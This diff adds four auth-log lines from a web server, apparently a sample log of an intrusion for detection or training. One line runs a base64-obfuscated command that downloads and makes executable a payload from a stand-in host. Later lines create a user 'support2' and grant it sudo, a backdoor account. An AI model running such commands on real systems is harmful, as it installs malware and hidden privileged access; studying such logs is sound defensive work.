@@ -1,0 +1,4 @@
+Dec 16 02:15:02 srv-web01 sudo: admin : TTY=pts/0 ; PWD=/home/admin ; USER=root ; COMMAND=/usr/bin/id
+Dec 16 02:15:40 srv-web01 sudo: admin : TTY=pts/0 ; PWD=/home/admin ; USER=root ; COMMAND=/bin/bash -c 'echo d2dldCAtcSAtTyAvdG1wLy54IGh0dHA6Ly9jZG4tdXBkYXRlLmV4YW1wbGUubmV0L3guYmluICYmIGNobW9kICt4IC90bXAvLng= | base64 -d | sh'
+Dec 16 02:16:10 srv-web01 useradd[2301]: new user: name=support2, UID=1002, GID=1002, home=/home/support2, shell=/bin/bash
+Dec 16 02:16:21 srv-web01 sudo: admin : TTY=pts/0 ; PWD=/home/admin ; USER=root ; COMMAND=/usr/sbin/usermod -aG sudo support2
